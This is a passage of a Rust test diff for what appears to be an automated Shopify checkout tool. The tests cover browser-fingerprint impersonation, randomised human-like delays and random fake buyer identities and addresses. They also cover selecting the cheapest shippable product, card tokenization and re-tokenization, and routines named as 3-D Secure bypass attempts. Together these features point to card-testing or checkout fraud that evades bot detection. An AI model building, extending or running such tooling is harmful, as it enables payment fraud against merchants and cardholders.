+        .is_ok());
+        assert!(build_impersonated_client_with_profile(
+            profiles
+                .iter()
+                .find(|p| p.browser_family == BrowserFamily::Safari)
+                .expect("safari profile")
+        )
+        .is_ok());
+        let mut ids = std::collections::HashSet::new();
+        for seed in 1..=12u64 {
+            ids.insert(DeviceProfile::live_profile_for_seed(seed).id);
+        }
+        assert!(ids.len() >= 3);
+        let profile = DeviceProfile::live_profile_for_seed(7);
+        let mut ctx = FlowContext::default();
+        ctx.device_profile = profile.clone();
+        let session = DynamicSession::new_with_proxy(ctx, None).expect("profile session");
+        assert_eq!(session.device_profile().id, profile.id);
+    }
+
+    #[test]
+    fn live_identity_addresses_are_random_and_currency_repicks_country() {
+        let mut ctx1 = FlowContext::default();
+        apply_api_identity_address(&mut ctx1, "shop.example.com", Some("USD"), None, 1);
+        let mut ctx2 = FlowContext::default();
+        apply_api_identity_address(&mut ctx2, "shop.example.com", Some("USD"), None, 2);
+        assert_ne!(ctx1.first_name, SYNTHETIC_QA_FIRST_NAME);
+        assert_ne!(ctx1.last_name, SYNTHETIC_QA_LAST_NAME);
+        assert_ne!(ctx1.email, SYNTHETIC_QA_EMAIL);
+        assert_ne!(
+            (
+                ctx1.first_name.clone(),
+                ctx1.last_name.clone(),
+                ctx1.email.clone()
+            ),
+            (
+                ctx2.first_name.clone(),
+                ctx2.last_name.clone(),
+                ctx2.email.clone()
+            )
+        );
+        assert_ne!(
+            (ctx1.address1.clone(), ctx1.postal_code.clone()),
+            (ctx2.address1.clone(), ctx2.postal_code.clone())
+        );
+        assert_eq!(ctx1.country_code, "US");
+        assert_eq!(full_street_address(&ctx1)["address2"], "");
+        assert_eq!(full_street_address(&ctx1)["address1"], ctx1.address1);
+
+        let mut gb = FlowContext::default();
+        apply_api_identity_address(&mut gb, "shop.example.co.uk", Some("GBP"), None, 9);
+        assert_eq!(gb.country_code, "GB");
+        assert_eq!(gb.currency, "GBP");
+        assert_eq!(gb.zone_code, "ENG");
+        assert!(!gb.email.contains("example.com"));
+        assert_eq!(currency_repick_country("US", "USD"), None);
+        assert_eq!(currency_repick_country("US", "GBP"), Some("GB"));
+        assert_eq!(currency_repick_country("GB", "CAD"), Some("CA"));
+
+        let us = builtin_address_records("US");
+        let gb_list = builtin_address_records("GB");
+        assert!(us.len() >= 8);
+        assert!(gb_list.len() >= 5);
+        assert!(us.iter().all(|a| a.address2.is_empty()));
+        assert!(gb_list.iter().all(|a| a.address2.is_empty()));
+        let pool = AddressPool::parse_json(
+            r#"[{"address1":"11 Pool St","address2":"","city":"Austin","province":"TX","zip":"78701","country":"US","phone":"5125550100"},{"address1":"22 Pool Ave","address2":"","city":"Denver","province":"CO","zip":"80202","country":"US","phone":"3035550100"}]"#,
+        )
+        .expect("pool");
+        let picked = select_random_address_for_country("US", Some(&pool), 42).expect("picked");
+        assert!(picked.address1 == "11 Pool St" || picked.address1 == "22 Pool Ave");
+        assert!(picked.address2.is_empty());
+    }
+
+    #[test]
+    fn product_fetch_headers_retry_helpers_and_header_fidelity() {
+        let profile = DeviceProfile::live_profile_for_seed(1);
+        let (request_url, headers) =
+            product_fetch_request_parts("https://shop.example.com/", &profile).expect("parts");
+        assert_eq!(
+            request_url,
+            "https://shop.example.com/products.json?limit=250"
+        );
+        assert_eq!(
+            headers.get("accept").unwrap(),
+            "application/json, text/javascript, */*; q=0.01"
+        );
+        assert_eq!(headers.get("referer").unwrap(), "https://shop.example.com/");
+        assert_eq!(headers.get("x-requested-with").unwrap(), "XMLHttpRequest");
+        assert_eq!(headers.get("sec-fetch-dest").unwrap(), "empty");
+        assert_eq!(headers.get("sec-fetch-mode").unwrap(), "cors");
+        assert_eq!(headers.get("sec-fetch-site").unwrap(), "same-origin");
+        assert_eq!(
+            headers.get("user-agent").unwrap(),
+            profile.user_agent.as_str()
+        );
+        assert_eq!(
+            headers.get("accept-language").unwrap(),
+            profile.accept_language.as_str()
+        );
+
+        assert_eq!(gql_retry_delay_ms(Some("2")), 2_000);
+        assert_eq!(gql_retry_delay_ms(Some("10")), 5_000);
+        assert_eq!(gql_retry_delay_ms(Some("bad")), 500);
+        assert_eq!(gql_retry_delay_ms(None), 500);
+        assert_eq!(product_fetch_retry_delay_ms(None, 0), 400);
+        assert_eq!(product_fetch_retry_delay_ms(None, 600), 1_000);
+        assert_eq!(product_fetch_retry_delay_ms(Some("3"), 0), 3_000);
+        assert_eq!(product_fetch_retry_delay_ms(Some("10"), 0), 5_000);
+        assert_eq!(
+            submit_recovery_wait_ms(SubmitRecoveryAction::RetryToken, &json!({"pollDelay": 500})),
+            500
+        );
+        assert_eq!(
+            submit_recovery_wait_ms(
+                SubmitRecoveryAction::RetryToken,
+                &json!({"pollDelay": 9_000})
+            ),
+            2_000
+        );
+        assert_eq!(
+            submit_recovery_wait_ms(
+                SubmitRecoveryAction::RetryToken,
+                &json!({"data": {"submitForCompletion": {"__typename": "Throttled", "pollAfter": 1}}})
+            ),
+            1_000
+        );
+        assert_eq!(
+            submit_recovery_wait_ms(
+                SubmitRecoveryAction::RefreshTaxes,
+                &json!({"pollDelay": 500})
+            ),
+            0
+        );
+
+        let mut ctx = FlowContext::default();
+        ctx.checkout_final_url = "https://shop.example.com/checkouts/cn/chk1?_r=tok".to_string();
+        ctx.source_token = "source-token-1".to_string();
+        ctx.checkout_build_id.clear();
+        let headers = checkout_document_headers(&ctx, false).expect("headers");
+        assert_eq!(
+            headers.get("referer").unwrap(),
+            "https://shop.example.com/checkouts/cn/chk1?_r=tok"
+        );
+        assert_eq!(
+            headers.get("x-checkout-web-source-id").unwrap(),
+            "source-token-1"
+        );
+        assert!(headers.get("x-checkout-web-build-id").is_none());
+
+        let mut session = DynamicSession::new_default().expect("session");
+        session.capture_checkout_url(&url("https://shop.example.com/checkouts/cn/chk2?_r=tok2"));
+        session.capture_checkout_html(r#"<meta name="serialized-sourceToken" content="src-2">"#);
+        assert_eq!(
+            session.ctx().checkout_final_url,
+            "https://shop.example.com/checkouts/cn/chk2?_r=tok2"
+        );
+        assert_eq!(session.ctx().source_token, "src-2");
+    }
+
+    #[test]
+    fn pci_headers_validation_and_direct_fallback_helpers() {
+        let mut ctx = FlowContext::default();
+        ctx.identification_signature = "ident-signature-1".to_string();
+        let card = CardInput::default();
+        let (_url, headers, _body) =
+            pci_sessions_request_parts_with_scope(&ctx, &card, "minky.com").expect("parts");
+        assert_eq!(headers.get("sec-fetch-storage-access").unwrap(), "active");
+        assert_eq!(
+            headers.get("shopify-identification-signature").unwrap(),
+            "ident-signature-1"
+        );
+        assert_eq!(
+            headers
+                .get("x-checkout-cardsink-caller-identification-signature")
+                .unwrap(),
+            "ident-signature-1"
+        );
+        assert_eq!(
+            headers.get("origin").unwrap(),
+            "https://checkout.pci.shopifyinc.com"
+        );
+        assert!(should_pci_direct_fallback(true, false));
+        assert!(!should_pci_direct_fallback(true, true));
+        assert!(!should_pci_direct_fallback(false, false));
+
+        let missing = test_http_response(
+            "200 OK",
+            &["Content-Type: application/json"],
+            r#"{"ok":true}"#,
+        );
+        let (base, _requests) = spawn_mock_server(1, move |_, _| missing.clone());
+        let mut session = DynamicSession::new_default().expect("session");
+        session.captured.pci_sessions_url = Some(format!("{base}/sessions"));
+        session.ctx_mut().identification_signature = "sig".to_string();
+        let _ = run_async(session.pci_sessions_tokenize(&card)).expect("tokenize missing");
+        assert!(!session.has_valid_vault_session());
+        assert_eq!(
+            session.captured_fields().pci_sessions_error.as_deref(),
+            Some("missing_id")
+        );
+
+        let success = test_http_response(
+            "200 OK",
+            &["Content-Type: application/json"],
+            r#"{"id":"vault-123"}"#,
+        );
+        let (base, _requests) = spawn_mock_server(1, move |_, _| success.clone());
+        let mut session = DynamicSession::new_default().expect("session");
+        session.captured.pci_sessions_url = Some(format!("{base}/sessions"));
+        session.ctx_mut().identification_signature = "sig".to_string();
+        let _ = run_async(session.pci_sessions_tokenize(&card)).expect("tokenize success");
+        assert!(session.has_valid_vault_session());
+        assert_eq!(session.ctx().vault_session_id, "vault-123");
+        assert!(session.captured_fields().pci_sessions_error.is_none());
+    }
+
+    #[test]
+    fn three_ds_classifier_action_url_capture_and_submit_failed_parity() {
+        assert_eq!(
+            classify_3ds_bypass_response(200, Some("application/json"), r#"{"ok":true}"#),
+            ThreeDsBypassOutcome::FrictionlessOk
+        );
+        assert_eq!(
+            classify_3ds_bypass_response(
+                200,
+                Some("text/html"),
+                r#"<html><form name="challengeForm"></form></html>"#
+            ),
+            ThreeDsBypassOutcome::ChallengeHtml
+        );
+        assert_eq!(
+            classify_3ds_bypass_response(302, None, ""),
+            ThreeDsBypassOutcome::ChallengeHtml
+        );
+        assert_eq!(
+            classify_3ds_bypass_response(403, None, "forbidden"),
+            ThreeDsBypassOutcome::FrictionlessFail
+        );
+
+        let mut session = DynamicSession::new_default().expect("session");
+        session.capture_poll_json(&json!({
+            "data": {"receipt": {
+                "__typename": "ActionRequiredReceipt",
+                "action": {
+                    "__typename": "CompletePaymentChallenge",
+                    "url": "https://acs.example.com/challenge"
+                }
+            }}
+        }));
+        assert_eq!(
+            session.captured_fields().action_url.as_deref(),
+            Some("https://acs.example.com/challenge")
+        );
+
+        let acs = test_http_response(
+            "200 OK",
+            &["Content-Type: application/json"],
+            r#"{"threeDSMethodData":"ok"}"#,
+        );
+        let (base, requests) = spawn_mock_server(1, move |_, _| acs.clone());
+        let outcome = run_async(session.attempt_3ds_bypass(&format!("{base}/challenge")));
+        assert_eq!(outcome, ThreeDsBypassOutcome::FrictionlessOk);
+        let recorded = requests.lock().expect("requests");
+        assert_eq!(recorded.len(), 1);
+        assert_eq!(recorded[0].header("sec-fetch-dest"), Some("document"));
+        assert_eq!(recorded[0].header("sec-fetch-site"), Some("cross-site"));
+
+        assert_eq!(
+            classify_submit_recovery_codes(&["TOO_MANY_REQUESTS".to_string()]),
+            SubmitRecoveryAction::RetryToken
+        );
+        assert_eq!(
+            classify_submit_recovery_codes(&["RATE_LIMITED".to_string()]),
+            SubmitRecoveryAction::RetryToken
+        );
+        assert_eq!(
+            classify_submit_recovery_codes(&["PAYMENTS_UNACCEPTABLE_PAYMENT_AMOUNT".to_string()]),
+            SubmitRecoveryAction::RefreshTaxes
+        );
+        assert_eq!(
+            classify_submit_recovery_codes(&["VALIDATION_CUSTOM".to_string()]),
+            SubmitRecoveryAction::RetokenizeCard
+        );
+        assert_eq!(
+            classify_submit_recovery_codes(&["PAYMENT_GATEWAY_VALIDATION_ERROR".to_string()]),
+            SubmitRecoveryAction::RetokenizeCard
+        );
+        let delivery_failed = analyze_submit_attempt(&json!({
+            "data": {"submitForCompletion": {
+                "__typename": "SubmitFailed",
+                "reason": "Delivery details may have changed"
+            }}
+        }));
+        assert_eq!(
+            delivery_failed.retry_action,
+            Some(SubmitRecoveryAction::RetryToken)
+        );
+        assert_eq!(
+            delivery_failed.first_error_code.as_deref(),
+            Some("DELIVERY_DELIVERY_LINE_DETAIL_CHANGED")
+        );
+        let throttle_with_receipt = analyze_submit_attempt(&json!({
+            "data": {"submitForCompletion": {
+                "__typename": "Throttled",
+                "receipt": {"__typename": "ProcessedReceipt", "id": "r1"}
+            }}
+        }));
+        assert!(throttle_with_receipt.retry_action.is_none());
+    }
+
+    #[test]
+    fn product_selection_old_cheapest_skip_rules_and_physical_fallback() {
+        let sample = json!({
+            "currency": "USD",
+            "products": [
+                {
+                    "id": 1,
+                    "handle": "donation-campaign",
+                    "product_type": "Misc",
+                    "variants": [{"id": 11, "available": true, "price": "1.00"}]
+                },
+                {
+                    "id": 2,
+                    "handle": "type-gift",
+                    "product_type": "E-Gift Card",
+                    "variants": [{"id": 21, "available": true, "price": "1.00"}]
+                },
+                {
+                    "id": 3,
+                    "handle": "type-donation",
+                    "product_type": "Donation",
+                    "variants": [{"id": 31, "available": true, "price": "1.00"}]
+                },
+                {
+                    "id": 4,
+                    "handle": "selling-plan",
+                    "product_type": "Shirt",
+                    "variants": [
+                        {"id": 41, "available": true, "price": "0.50", "requires_selling_plan": true},
+                        {"id": 42, "available": true, "price": "9.00"}
+                    ]
+                },
+                {
+                    "id": 5,
+                    "handle": "mixed-avail",
+                    "product_type": "Misc",
+                    "variants": [
+                        {"id": 51, "price": "2.00"},
+                        {"id": 52, "available": true, "price": "5.00", "requires_shipping": false}
+                    ]
+                },
+                {
+                    "id": 6,
+                    "handle": "avail-cheaper",
+                    "product_type": "Misc",
+                    "variants": [
+                        {"id": 61, "available": true, "price": "4.75", "requires_shipping": true, "requires_selling_plan": false}
+                    ]
+                }
+            ]
+        });
+        let selected =
+            ProductSelection::from_products_json(&sample.to_string()).expect("cheapest valid");
+        // Missing-availability 2.00 is skipped in the available-first pass;
+        // cheapest explicitly available variant is 4.75.
+        assert_eq!(selected.variant_id, "61");
+        assert_eq!(selected.product_id, "6");
+        assert_eq!(selected.handle, "avail-cheaper");
+        assert_eq!(selected.price, 4.75);
+        assert!(selected.requires_shipping);
+        assert_eq!(selected.currency.as_deref(), Some("USD"));
+
+        let unknown_avail_valid = json!({
+            "products": [{
+                "id": 7,
+                "handle": "No-Avail-Case",
+                "product_type": "Misc",
+                "variants": [{"id": 71, "price": "3.25"}]
+            }]
+        });
+        let fallback =
+            ProductSelection::from_value(&unknown_avail_valid).expect("unknown availability pass");
+        assert_eq!(fallback.variant_id, "71");
+        assert_eq!(fallback.price, 3.25);
+        assert_eq!(fallback.handle, "no-avail-case");
+        assert!(fallback.requires_shipping);
+
+        let catalog = json!({
+            "products": [
+                {
+                    "id": 10,
+                    "handle": "digital",
+                    "product_type": "Misc",
+                    "variants": [
+                        {"id": 101, "available": true, "price": "1.00", "requires_shipping": false}
+                    ]
+                },
+                {
+                    "id": 11,
+                    "handle": "physical",
+                    "product_type": "Misc",
+                    "variants": [
+                        {"id": 111, "available": true, "price": "0.50", "requires_shipping": true, "requires_selling_plan": true},
+                        {"id": 112, "available": true, "price": "4.00", "requires_shipping": true},
+                        {"id": 113, "available": false, "price": "2.00", "requires_shipping": true},
+                        {"id": 114, "available": true, "price": "1.50"}
+                    ]
+                }
+            ]
+        });
+        let normal = ProductSelection::from_value(&catalog).expect("normal digital");
+        assert_eq!(normal.variant_id, "101");
+        assert!(!normal.requires_shipping);
+        let physical = ProductSelection::from_value_physical(&catalog).expect("physical");
+        assert_eq!(physical.variant_id, "112");
+        assert_eq!(physical.price, 4.0);
+        assert!(physical.requires_shipping);
+        let physical_alias =
+            select_physical_product_from_products_json(&catalog.to_string()).expect("alias");
+        assert_eq!(physical_alias, physical);
+        let preferred =
+            select_preferred_product_from_products_json(&catalog.to_string()).expect("preferred");
+        assert_eq!(preferred.variant_id, "112");
+        assert!(preferred.requires_shipping);
+    }
+
+    #[test]
+    fn ap_digital_requires_shipping_payload_shapes_and_flow_gate() {
+        let mut ctx = FlowContext::default();
+        ctx.requires_shipping = false;
+        ctx.stable_id = "stable-digital".to_string();
+        ctx.delivery_handle.clear();
+
+        let cold = proposal_request_body_ap_shipping_cold(&ctx);
+        let cold_delivery = &cold["variables"]["delivery"];
+        assert_eq!(cold_delivery["deliveryLines"], json!([]));
+        assert_eq!(
+            cold_delivery["noDeliveryRequired"],
+            json!([{"stableId": "stable-digital"}])
+        );
+        assert_eq!(cold_delivery["useProgressiveRates"], false);
+        assert_eq!(cold_delivery["supportsSplitShipping"], true);
+        assert!(cold_delivery["prefetchShippingRatesStrategy"].is_null());
+
+        let full = proposal_request_body_ap_shipping(&ctx);
+        assert_eq!(full["variables"]["delivery"]["deliveryLines"], json!([]));
+        assert_eq!(
+            full["variables"]["delivery"]["noDeliveryRequired"],
+            json!([{"stableId": "stable-digital"}])
+        );
+
+        let delivery = proposal_request_body_ap_delivery(&ctx);
+        let delivery_obj = &delivery["variables"]["delivery"];
+        let line = &delivery_obj["deliveryLines"][0];
+        assert!(line.get("destination").is_none());
+        assert_eq!(line["deliveryMethodTypes"], json!(["NONE"]));
+        assert_eq!(
+            line["targetMerchandiseLines"],
+            json!({"lines": [{"stableId": "stable-digital"}]})
+        );
+        assert_eq!(line["expectedTotalPrice"], json!({"any": true}));
+        assert_eq!(line["destinationChanged"], true);
+        assert_eq!(line["selectedDeliveryStrategy"]["options"], json!({}));
+        assert!(line["selectedDeliveryStrategy"]
+            .get("deliveryStrategyMatchingConditions")
+            .is_some());
+        assert_eq!(delivery_obj["noDeliveryRequired"], json!([]));
+        assert_eq!(delivery_obj["useProgressiveRates"], false);
+        assert_eq!(
+            delivery["variables"]["payment"]["billingAddress"]["streetAddress"]["address2"],
+            ""
+        );
+
+        let submit = submit_request_body_ap_flow(&ctx);
+        let submit_delivery = &submit["variables"]["input"]["delivery"];
+        let submit_line = &submit_delivery["deliveryLines"][0];
+        assert!(submit_line.get("destination").is_none());
+        assert_eq!(submit_line["deliveryMethodTypes"], json!(["NONE"]));
+        assert_eq!(
+            submit_line["targetMerchandiseLines"],
+            json!({"lines": [{"stableId": "stable-digital"}]})
+        );
+        assert_eq!(submit_line["expectedTotalPrice"], json!({"any": true}));
+        assert_eq!(submit_line["destinationChanged"], true);
+        assert_eq!(submit_delivery["noDeliveryRequired"], json!([]));
+        assert_eq!(submit_delivery["useProgressiveRates"], false);
+        assert_eq!(submit_delivery["supportsSplitShipping"], true);
+        assert_eq!(
+            submit["variables"]["input"]["payment"]["paymentLines"][0]["paymentMethod"]
+                ["directPaymentMethod"]["billingAddress"]["streetAddress"]["address2"],
+            ""
+        );
+
+        let shipping_ctx = FlowContext::default();
+        let shipping_submit = submit_request_body_ap_flow(&shipping_ctx);
+        assert_eq!(
+            shipping_submit["variables"]["input"]["delivery"]["deliveryLines"][0]
+                ["deliveryMethodTypes"],
+            json!(["SHIPPING"])
+        );
+
+        let ready = ApProposalFlowReport {
+            shipping_result_type: Some("NegotiationResultAvailable".to_string()),
+            delivery_result_type: Some("NegotiationResultAvailable".to_string()),
+            ..ApProposalFlowReport::default()
+        };
+        assert_eq!(ap_proposal_flow_block_reason(&ready, &ctx), None);
+        let mut shipping_missing_handle = ctx.clone();
+        shipping_missing_handle.requires_shipping = true;
+        let reason = ap_proposal_flow_block_reason(&ready, &shipping_missing_handle)
+            .expect("shipping needs delivery handle");
+        assert!(reason.contains("delivery"));
+    }
+
+    #[test]
+    fn live_ua_fixture_parser_loader_and_fallback_profiles() {
+        use crate::BrowserFamily;
+        let raw = r#"[
+            {"user_agent":"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/121.0.0.0 Safari/537.36","accept":"*/*"},
+            {"user_agent":"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/121.0.0.0 Safari/537.36","accept":"*/*"},
+            {"user_agent":"   ","accept":"*/*"},
+            {"user_agent":"Mozilla/5.0 (Android 13; Mobile; rv:129.0) Gecko/20100101 Firefox/129.0","accept":"*/*"},
+            {"user_agent":"Mozilla/5.0 (Macintosh; Intel Mac OS X 14_3) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/143.0.0.0 Safari/537.36 Edg/143.0.0.0","accept":"*/*"},
+            {"user_agent":"Mozilla/5.0 (Macintosh; Intel Mac OS X 14_3) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.4 Safari/605.1.15","accept":"*/*"},
+            {"user_agent":"Mozilla/5.0 (iPhone; CPU iPhone OS 17_0 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.0 Mobile/15E148 Safari/604.1","accept":"*/*"},
+            {"user_agent":"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36","accept":"*/*"}
+        ]"#;
+        let parsed = DeviceProfile::parse_live_profiles_json(raw);
+        assert_eq!(parsed.len(), 6);
+        for profile in &parsed {
+            assert!(
+                profile.coherence_errors().is_empty(),
+                "{}: {:?}",
+                profile.id,
+                profile.coherence_errors()
+            );
+        }
+        let chrome_121 = parsed
+            .iter()
+            .find(|profile| profile.user_agent.contains("Chrome/121."))
+            .expect("chrome 121");
+        assert_eq!(
+            format!("{:?}", chrome_121.emulation_profile().0),
+            "Chrome120"
+        );
+        let firefox = parsed
+            .iter()
+            .find(|profile| profile.browser_family == BrowserFamily::Firefox)
+            .expect("firefox");
+        assert_eq!(firefox.os_platform, "Android");
+        assert_eq!(format!("{:?}", firefox.emulation_profile().0), "Firefox128");
+        let edge = parsed
+            .iter()
+            .find(|profile| profile.browser_family == BrowserFamily::Edge)
+            .expect("edge");
+        assert_eq!(edge.os_platform, "macOS");
+        assert_eq!(format!("{:?}", edge.emulation_profile().0), "Edge143");
+        let ios = parsed
+            .iter()
+            .find(|profile| profile.os_platform == "iOS")
+            .expect("ios");
+        assert!(format!("{:?}", ios.emulation_profile().0).starts_with("SafariIos"));
+        let chrome_150 = parsed
+            .iter()
+            .find(|profile| profile.browser_version.starts_with("149"))
+            .expect("capped chrome 150");
+        assert!(chrome_150.user_agent.contains("Chrome/149."));
+        assert_eq!(
+            format!("{:?}", chrome_150.emulation_profile().0),
+            "Chrome149"
+        );
+        assert!(DeviceProfile::parse_live_profiles_json("not json").is_empty());
+        let builtin = DeviceProfile::builtin_live_profiles();
+        assert_eq!(builtin.len(), 12);
+        assert!(builtin
+            .iter()
+            .all(|profile| profile.coherence_errors().is_empty()));
+        if let Some(path) = resolve_live_ua_profile_path() {
+            let raw = fs::read_to_string(path).expect("ua fixture");
+            let loaded = DeviceProfile::parse_live_profiles_json(&raw);
+            assert!(loaded.len() >= 12);
+            assert!(loaded.len() <= 496);
+            assert!(loaded
+                .iter()
+                .all(|profile| profile.coherence_errors().is_empty()));
+        }
+    }
+
+    #[test]
+    fn timeouts_pacing_and_old_retry_guard_helpers() {
+        assert_eq!(
+            session_client_timeouts(),
+            (Duration::from_secs(7), Duration::from_secs(4))
+        );
+        assert_eq!(SESSION_CLIENT_TOTAL_TIMEOUT_SECS, 7);
+        assert_eq!(SESSION_CLIENT_CONNECT_TIMEOUT_SECS, 4);
+        assert_eq!(
+            (
+                PRE_CART_GAP_BASE_MS,
+                PRE_CART_GAP_BASE_MS + PRE_CART_GAP_SPAN_MS
+            ),
+            (100, 300)
+        );
+        assert_eq!(
+            (
+                PRE_CHECKOUT_GAP_BASE_MS,
+                PRE_CHECKOUT_GAP_BASE_MS + PRE_CHECKOUT_GAP_SPAN_MS
+            ),
+            (100, 300)
+        );
+        assert_eq!(
+            (
+                PRE_VAULT_GAP_BASE_MS,
+                PRE_VAULT_GAP_BASE_MS + PRE_VAULT_GAP_SPAN_MS
+            ),
+            (200, 500)
+        );
+        assert_eq!(
+            (
+                PRE_SUBMIT_GAP_BASE_MS,
+                PRE_SUBMIT_GAP_BASE_MS + PRE_SUBMIT_GAP_SPAN_MS
+            ),
+            (150, 400)
+        );
+        assert_eq!(
+            (
+                PRE_PROPOSAL_GAP_BASE_MS,
+                PRE_PROPOSAL_GAP_BASE_MS + PRE_PROPOSAL_GAP_SPAN_MS
+            ),
+            (150, 500)
+        );
+        assert_eq!(
+            human_dwell_ms(PRE_CART_GAP_BASE_MS, PRE_CART_GAP_SPAN_MS, 0),
+            100
+        );
+        assert_eq!(
+            human_dwell_ms(PRE_CART_GAP_BASE_MS, PRE_CART_GAP_SPAN_MS, 200),
+            300
+        );
+        assert_eq!(
+            human_dwell_ms(PRE_VAULT_GAP_BASE_MS, PRE_VAULT_GAP_SPAN_MS, 300),
+            500
+        );
+        assert_eq!(
+            human_dwell_ms(PRE_SUBMIT_GAP_BASE_MS, PRE_SUBMIT_GAP_SPAN_MS, 250),
+            400
+        );
+        assert_eq!(
+            human_dwell_ms(PRE_PROPOSAL_GAP_BASE_MS, PRE_PROPOSAL_GAP_SPAN_MS, 350),
+            500
+        );
+        assert_eq!(SITE_RETRY_SECOND_ATTEMPT_GUARD_SECS, 18);
+        assert!(site_retry_attempt_allowed(0, Duration::from_secs(99)));
+        assert!(site_retry_attempt_allowed(1, Duration::from_secs(18)));
+        assert!(!site_retry_attempt_allowed(
+            1,
+            Duration::from_millis(18_001)
+        ));
+        assert!(!site_retry_attempt_allowed(2, Duration::from_secs(20)));
+    }
+
+    #[test]
+    fn submit_recovery_wait_seller_fields_revault_and_message_fallbacks() {
+        assert_eq!(
+            classify_submit_recovery_codes(&["DELIVERY_ADDRESS".to_string()]),
+            SubmitRecoveryAction::ReproposeDelivery
+        );
+        assert_eq!(
+            classify_submit_recovery_codes(&["DELIVERY_ADDRESS_INVALID".to_string()]),
+            SubmitRecoveryAction::ReproposeDelivery
+        );
+        assert_eq!(
+            classify_submit_recovery_codes(&["MERCHANDISE_EXPECTED_PRICE_MISMATCH".to_string()]),
+            SubmitRecoveryAction::RetryToken
+        );
+        assert_eq!(
+            classify_submit_recovery_codes(&["ORDER_TOTAL_CHANGED".to_string()]),
+            SubmitRecoveryAction::RetryToken
+        );
+
+        let combined = analyze_submit_attempt(&json!({
+            "data": {"submitForCompletion": {
+                "__typename": "SubmitRejected",
+                "errors": [
+                    {"code": "PAYMENTS_UNACCEPTABLE_PAYMENT_AMOUNT"},
+                    {"code": "WAITING_PENDING_TERMS"}
+                ],
+                "sellerProposal": {"tax": {"__typename": "PendingTerms", "pollDelay": 750}}
+            }}
+        }));
+        assert_eq!(
+            combined.retry_action,
+            Some(SubmitRecoveryAction::RetryToken)
+        );
+        assert_eq!(
+            submit_recovery_wait_ms(SubmitRecoveryAction::RetryToken, &json!({"pollDelay": 750})),
+            750
+        );
+
+        for (message, expected) in [
+            (
+                "Missing credit card session information",
+                SubmitRecoveryAction::RetokenizeCard,
+            ),
+            (
+                "Delivery details may have changed",
+                SubmitRecoveryAction::ReproposeDelivery,
+            ),
+            (
+                "The new tax must be accepted",
+                SubmitRecoveryAction::RefreshTaxes,
+            ),
+            ("Order total has changed", SubmitRecoveryAction::RetryToken),
+        ] {
+            let analyzed = analyze_submit_attempt(&json!({
+                "data": {"submitForCompletion": {
+                    "__typename": "SubmitRejected",
+                    "errors": [{"localizedMessage": message}]
+                }}
+            }));
+            assert_eq!(analyzed.retry_action, Some(expected), "message {message}");
+        }
+
+        let mut session = DynamicSession::new_default().expect("session");
+        session.ctx.tax_amount = "1.00".to_string();
+        session.ctx.total_amount = "10.00".to_string();
+        session.ctx.shipping_amount = "2.00".to_string();
+        session.ctx.delivery_handle = "old-handle".to_string();
+        session.ctx.payment_method_identifier = "old-pm".to_string();
+        session.ctx.taxes_included = true;
+        let rejected = json!({
+            "data": {"submitForCompletion": {
+                "__typename": "SubmitRejected",
+                "errors": [{"code": "PAYMENTS_UNACCEPTABLE_PAYMENT_AMOUNT"}],
+                "sellerProposal": {
+                    "transformerFingerprintV2": "fp-new",
+                    "merchandise": {"taxesIncluded": false},
+                    "tax": {
+                        "__typename": "FilledTaxTerms",
+                        "totalTaxAndDutyAmount": {
+                            "value": {"amount": "4.20", "currencyCode": "GBP"}
+                        }
+                    },
+                    "checkoutTotal": {
+                        "value": {"amount": "23.45", "currencyCode": "GBP"}
+                    },
+                    "delivery": {"deliveryLines": [{
+                        "selectedDeliveryStrategy": {
+                            "handle": "handle-new",
+                            "amount": {
+                                "value": {"amount": "5.50", "currencyCode": "GBP"}
+                            }
+                        }
+                    }]},
+                    "payment": {"availablePaymentLines": [{
+                        "paymentMethod": {"paymentMethodIdentifier": "pm-new"}
+                    }]}
+                }
+            }}
+        });
+        session.apply_submit_recovery(SubmitRecoveryAction::RefreshTaxes, &rejected);
+        assert!(!session.ctx().taxes_included);
+        assert_eq!(session.ctx().tax_amount, "4.20");
+        assert_eq!(session.ctx().total_amount, "23.45");
+        assert_eq!(session.ctx().shipping_amount, "5.50");
+        assert_eq!(session.ctx().delivery_handle, "handle-new");
+        assert_eq!(session.ctx().payment_method_identifier, "pm-new");
+        assert_eq!(
+            session.ctx().transformer_fingerprint_v2.as_deref(),
+            Some("fp-new")
+        );
+        assert!(session.ctx().use_explicit_submit_taxes);
+        let submit = submit_request_body_ap_flow(session.ctx());
+        assert_eq!(
+            submit["variables"]["input"]["taxes"]["proposedTotalAmount"]["value"]["amount"],
+            "4.20"
+        );
+        assert_eq!(
+            submit["variables"]["input"]["delivery"]["deliveryLines"][0]
+                ["selectedDeliveryStrategy"]["deliveryStrategyByHandle"]["handle"],
+            "handle-new"
+        );
+        assert_eq!(
+            submit["variables"]["input"]["delivery"]["deliveryLines"][0]["expectedTotalPrice"]
+                ["value"]["amount"],
+            "5.50"
+        );
+        assert_eq!(
+            submit["variables"]["input"]["transformerFingerprintV2"],
+            "fp-new"
+        );
+
+        let missing = test_http_response(
+            "200 OK",
+            &["Content-Type: application/json"],
+            r#"{"ok":true}"#,
+        );
+        let (base, requests) = spawn_mock_server(1, move |_, _| missing.clone());
+        let mut session = DynamicSession::new_default().expect("session");
+        session.ctx.vault_session_id = "stale-vault".to_string();
+        session.captured.vault_session_id_captured = true;
+        session.captured.pci_sessions_url = Some(format!("{base}/sessions"));
+        session.ctx.identification_signature = "sig".to_string();
+        session.last_card = Some(CardInput::default());
+        session.apply_submit_recovery(
+            SubmitRecoveryAction::RetokenizeCard,
+            &json!({"data": {"submitForCompletion": {"__typename": "SubmitRejected"}}}),
+        );
+        assert!(!session.has_valid_vault_session());
+        let error = run_async(session.retokenize_card_for_submit()).expect_err("no vault");
+        assert!(error.to_string().contains("vault"));
+        assert!(!session.has_valid_vault_session());
+        assert_eq!(requests.lock().expect("requests").len(), 1);
+
+        let success = test_http_response(
+            "200 OK",
+            &["Content-Type: application/json"],
+            r#"{"id":"vault-fresh"}"#,
+        );
+        let (base, requests) = spawn_mock_server(1, move |_, _| success.clone());
+        let mut session = DynamicSession::new_default().expect("session");
+        session.ctx.vault_session_id = "stale-vault".to_string();
